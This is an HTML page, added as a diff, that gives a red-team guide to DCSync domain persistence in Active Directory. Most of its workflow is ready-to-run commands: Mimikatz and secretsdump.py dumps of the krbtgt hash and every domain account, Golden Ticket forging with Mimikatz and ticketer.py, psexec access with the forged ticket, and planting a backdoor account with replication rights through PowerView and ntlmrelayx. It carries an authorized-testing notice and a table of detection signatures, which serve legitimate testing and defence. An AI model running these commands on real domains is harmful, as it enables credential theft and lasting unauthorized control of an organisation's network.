@@ -1,0 +1,288 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Conducting Domain Persistence with DCSync | risks.dev</title>
+<meta name="description" content="Perform DCSync attacks by abusing MS-DRSR replication rights (DS-Replication-Get-Changes/-All) to impersonate a Domain Controller and extract KRBTGT,...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/conducting-domain-persistence-with-dcsync">
+<meta property="og:title" content="Conducting Domain Persistence with DCSync | risks.dev">
+<meta property="og:description" content="Perform DCSync attacks by abusing MS-DRSR replication rights (DS-Replication-Get-Changes/-All) to impersonate a Domain Controller and extract KRBTGT,...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/conducting-domain-persistence-with-dcsync">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/red-teaming">Red teaming</a></nav>
+<h1>Conducting Domain Persistence with DCSync</h1>
+<p class="lead">Perform DCSync attacks by abusing MS-DRSR replication rights (DS-Replication-Get-Changes/-All) to impersonate a Domain Controller and extract KRBTGT, Domain Admin, and service account hashes for Golden Ticket forging, typically with Mimikatz. Use in authorized engagements after finding principals with replication rights, to establish long-term domain persistence, or to validate detections for replication abuse.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-overview">Overview</a></li><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-objectives">Objectives</a></li><li><a href="#s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-tools-and-resources">Tools and Resources</a></li><li><a href="#s-critical-hashes-to-extract">Critical Hashes to Extract</a></li><li><a href="#s-detection-signatures">Detection Signatures</a></li><li><a href="#s-validation-criteria">Validation Criteria</a></li></ul></details>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Unauthorized use against systems you do not own or have written permission to test is illegal and may violate computer fraud laws.</p>
+</blockquote>
+<h2 id="s-overview">Overview</h2>
+<p>DCSync is an attack technique that abuses the Microsoft Directory Replication Service Remote Protocol (MS-DRSR) to impersonate a Domain Controller and request password data from the target DC. The attack was introduced by Benjamin Delpy (Mimikatz author) and Vincent Le Toux, leveraging the DS-Replication-Get-Changes and DS-Replication-Get-Changes-All extended rights. Any principal (user or computer) with these rights can replicate password hashes for any account in the domain, including the KRBTGT account. With the KRBTGT hash, attackers can forge Golden Tickets for indefinite domain persistence. DCSync is categorized as MITRE ATT&amp;CK T1003.006 and is a critical post-exploitation technique used by APT groups including APT28 (Fancy Bear), APT29 (Cozy Bear), and FIN6.</p>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When conducting security assessments that involve conducting domain persistence with dcsync</li>
+<li>When following incident response procedures for related security events</li>
+<li>When performing scheduled security testing or auditing activities</li>
+<li>When validating security controls through hands-on testing</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Familiarity with red teaming concepts and tools</li>
+<li>Access to a test or lab environment for safe execution</li>
+<li>Python 3.8+ with required dependencies installed</li>
+<li>Appropriate authorization for any testing activities</li>
+</ul>
+<h2 id="s-objectives">Objectives</h2>
+<ul>
+<li>Identify accounts with DCSync (replication) rights in Active Directory</li>
+<li>Perform DCSync using Mimikatz or Impacket&#39;s secretsdump.py</li>
+<li>Extract the KRBTGT account hash for Golden Ticket creation</li>
+<li>Dump all domain user password hashes for credential analysis</li>
+<li>Forge Golden Tickets for persistent domain access</li>
+<li>Grant DCSync rights to a controlled account for alternative persistence</li>
+<li>Document the attack chain and persistence mechanisms</li>
+</ul>
+<h2 id="s-mitre-att-ck-mapping">MITRE ATT&amp;CK Mapping</h2>
+<ul>
+<li><strong>T1003.006</strong> - OS Credential Dumping: DCSync</li>
+<li><strong>T1558.001</strong> - Steal or Forge Kerberos Tickets: Golden Ticket</li>
+<li><strong>T1222.001</strong> - File and Directory Permissions Modification: Windows</li>
+<li><strong>T1098</strong> - Account Manipulation</li>
+<li><strong>T1078.002</strong> - Valid Accounts: Domain Accounts</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-phase-1-identify-accounts-with-dcsync-rights">Phase 1: Identify Accounts with DCSync Rights</h3>
+<ol>
+<li>Enumerate principals with replication rights:<pre tabindex="0"><code># Using PowerView
+Get-DomainObjectAcl -SearchBase &quot;DC=domain,DC=local&quot; -ResolveGUIDs |
+  Where-Object { ($_.ObjectAceType -match 'Replicating') -and
+                 ($_.ActiveDirectoryRights -match 'ExtendedRight') } |
+  Select-Object SecurityIdentifier, ObjectAceType
+
+# Using BloodHound Cypher query
+MATCH (u)-[:DCSync|GetChanges|GetChangesAll*1..]-&gt;(d:Domain)
+RETURN u.name, d.name</code></pre>
+</li>
+<li>Using Impacket&#39;s FindDelegation or custom LDAP query:<pre tabindex="0"><code># Check with Impacket
+findDelegation.py domain.local/user:'Password123' -dc-ip 10.10.10.1</code></pre>
+</li>
+<li>Default accounts with DCSync rights:<ul>
+<li>Domain Admins</li>
+<li>Enterprise Admins</li>
+<li>Domain Controllers group</li>
+<li>SYSTEM on Domain Controllers</li>
+</ul>
+</li>
+</ol>
+<h3 id="s-phase-2-dcsync-credential-extraction">Phase 2: DCSync Credential Extraction</h3>
+<ol>
+<li>Using Mimikatz (Windows):<pre tabindex="0"><code># Dump specific account (KRBTGT for Golden Ticket)
+mimikatz.exe &quot;lsadump::dcsync /domain:domain.local /user:krbtgt&quot;
+
+# Dump Domain Admin
+mimikatz.exe &quot;lsadump::dcsync /domain:domain.local /user:administrator&quot;
+
+# Dump all domain accounts
+mimikatz.exe &quot;lsadump::dcsync /domain:domain.local /all /csv&quot;</code></pre>
+</li>
+<li>Using Impacket secretsdump.py (Linux):<pre tabindex="0"><code># Dump all credentials
+secretsdump.py domain.local/admin:'Password123'@10.10.10.1
+
+# Dump specific user
+secretsdump.py -just-dc-user krbtgt domain.local/admin:'Password123'@10.10.10.1
+
+# Dump only NTLM hashes (no Kerberos keys)
+secretsdump.py -just-dc-ntlm domain.local/admin:'Password123'@10.10.10.1
+
+# Using Kerberos authentication
+export KRB5CCNAME=admin.ccache
+secretsdump.py -k -no-pass domain.local/admin@DC01.domain.local</code></pre>
+</li>
+</ol>
+<h3 id="s-phase-3-golden-ticket-creation">Phase 3: Golden Ticket Creation</h3>
+<ol>
+<li>Using Mimikatz with extracted KRBTGT hash:<pre tabindex="0"><code># Create Golden Ticket
+mimikatz.exe &quot;kerberos::golden /user:administrator /domain:domain.local \
+  /sid:S-1-5-21-XXXXXXXXXX-XXXXXXXXXX-XXXXXXXXXX \
+  /krbtgt:&lt;krbtgt_ntlm_hash&gt; /ptt&quot;
+
+# Create with specific group memberships
+mimikatz.exe &quot;kerberos::golden /user:fakeadmin /domain:domain.local \
+  /sid:S-1-5-21-XXXXXXXXXX \
+  /krbtgt:&lt;krbtgt_ntlm_hash&gt; \
+  /groups:512,513,518,519,520 /ptt&quot;</code></pre>
+</li>
+<li>Using Impacket ticketer.py (Linux):<pre tabindex="0"><code># Create Golden Ticket
+ticketer.py -nthash &lt;krbtgt_ntlm_hash&gt; -domain-sid S-1-5-21-XXXXXXXXXX \
+  -domain domain.local administrator
+
+# Use the ticket
+export KRB5CCNAME=administrator.ccache
+psexec.py -k -no-pass domain.local/administrator@DC01.domain.local</code></pre>
+</li>
+</ol>
+<h3 id="s-phase-4-persistence-via-dcsync-rights">Phase 4: Persistence via DCSync Rights</h3>
+<ol>
+<li>Grant DCSync rights to a controlled account for persistence:<pre tabindex="0"><code># Using PowerView - Add DS-Replication-Get-Changes-All rights
+Add-DomainObjectAcl -TargetIdentity &quot;DC=domain,DC=local&quot; \
+  -PrincipalIdentity backdoor_user -Rights DCSync
+
+# Verify rights were added
+Get-DomainObjectAcl -SearchBase &quot;DC=domain,DC=local&quot; -ResolveGUIDs |
+  Where-Object { $_.SecurityIdentifier -match &quot;backdoor_user_SID&quot; }</code></pre>
+</li>
+<li>Using ntlmrelayx.py for automated DCSync rights escalation:<pre tabindex="0"><code># Relay authentication to add DCSync rights
+ntlmrelayx.py -t ldap://DC01.domain.local --escalate-user backdoor_user</code></pre>
+</li>
+</ol>
+<h2 id="s-tools-and-resources">Tools and Resources</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+<th>Platform</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Mimikatz</td>
+<td>DCSync extraction, Golden Ticket creation</td>
+<td>Windows</td>
+</tr>
+<tr>
+<td>secretsdump.py</td>
+<td>Remote DCSync (Impacket)</td>
+<td>Linux (Python)</td>
+</tr>
+<tr>
+<td>ticketer.py</td>
+<td>Golden Ticket creation (Impacket)</td>
+<td>Linux (Python)</td>
+</tr>
+<tr>
+<td>PowerView</td>
+<td>ACL enumeration and modification</td>
+<td>Windows (PowerShell)</td>
+</tr>
+<tr>
+<td>Rubeus</td>
+<td>Kerberos ticket manipulation</td>
+<td>Windows (.NET)</td>
+</tr>
+<tr>
+<td>ntlmrelayx.py</td>
+<td>DCSync rights escalation via relay</td>
+<td>Linux (Python)</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-critical-hashes-to-extract">Critical Hashes to Extract</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Account</th>
+<th>Purpose</th>
+<th>Persistence Value</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>krbtgt</td>
+<td>Golden Ticket creation</td>
+<td>Indefinite domain access</td>
+</tr>
+<tr>
+<td>Administrator</td>
+<td>Direct DA access</td>
+<td>Immediate privileged access</td>
+</tr>
+<tr>
+<td>Service accounts</td>
+<td>Lateral movement</td>
+<td>Service access across domain</td>
+</tr>
+<tr>
+<td>Computer accounts</td>
+<td>Silver Ticket creation</td>
+<td>Service-level impersonation</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-detection-signatures">Detection Signatures</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Indicator</th>
+<th>Detection Method</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>DrsGetNCChanges RPC calls from non-DC sources</td>
+<td>Network monitoring for DRSUAPI traffic from unusual IPs</td>
+</tr>
+<tr>
+<td>Event 4662 with Replicating Directory Changes GUIDs</td>
+<td>Windows Security Log on DC (1131f6aa-/1131f6ad- GUIDs)</td>
+</tr>
+<tr>
+<td>Event 4624 with Golden Ticket anomalies</td>
+<td>Logon events with impossible SIDs or non-existent users</td>
+</tr>
+<tr>
+<td>ACL modifications on domain root object</td>
+<td>Event 5136 (directory service changes)</td>
+</tr>
+<tr>
+<td>Replication traffic volume spike</td>
+<td>Network baseline deviation monitoring</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-validation-criteria">Validation Criteria</h2>
+<ul>
+<li><input disabled="" type="checkbox"> Accounts with DCSync rights enumerated</li>
+<li><input disabled="" type="checkbox"> KRBTGT hash extracted via DCSync</li>
+<li><input disabled="" type="checkbox"> All domain credentials dumped successfully</li>
+<li><input disabled="" type="checkbox"> Golden Ticket forged and validated for DA access</li>
+<li><input disabled="" type="checkbox"> DCSync rights persistence mechanism established (if in scope)</li>
+<li><input disabled="" type="checkbox"> Access to Domain Controller validated with Golden Ticket</li>
+<li><input disabled="" type="checkbox"> Evidence documented with hash values and timestamps</li>
+<li><input disabled="" type="checkbox"> Remediation recommendations provided (double KRBTGT reset, ACL audit)</li>
+</ul>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/red-teaming">Red teaming</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>conducting-domain-persistence-with-dcsync</code></li>
+<li>MITRE ATT&amp;CK: T1003.006, T1207, T1098</li>
+<li>NIST CSF: ID.RA-01, GV.OV-02, DE.AE-07</li>
+<li>Tools: <a href="/wiki/security-tools#t-mimikatz">Mimikatz</a>, <a href="/wiki/security-tools#t-secretsdump-py">secretsdump.py</a>, <a href="/wiki/security-tools#t-ticketer-py">ticketer.py</a>, <a href="/wiki/security-tools#t-powerview">PowerView</a>, <a href="/wiki/security-tools#t-rubeus">Rubeus</a>, <a href="/wiki/security-tools#t-ntlmrelayx-py">ntlmrelayx.py</a></li>
+<li><a href="/skills/conducting-domain-persistence-with-dcsync/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/detecting-dcsync-attack-in-active-directory">Detecting DCSync Attack in Active Directory</a></li><li><a href="/wiki/guides/detecting-golden-ticket-forgery">Detecting Golden Ticket Forgery</a></li><li><a href="/wiki/guides/hunting-for-dcsync-attacks">Hunting for DCSync Attacks</a></li><li><a href="/wiki/guides/detecting-credential-dumping-techniques">Detecting Credential Dumping Techniques</a></li><li><a href="/wiki/guides/detecting-mimikatz-execution-patterns">Detecting Mimikatz Execution Patterns</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
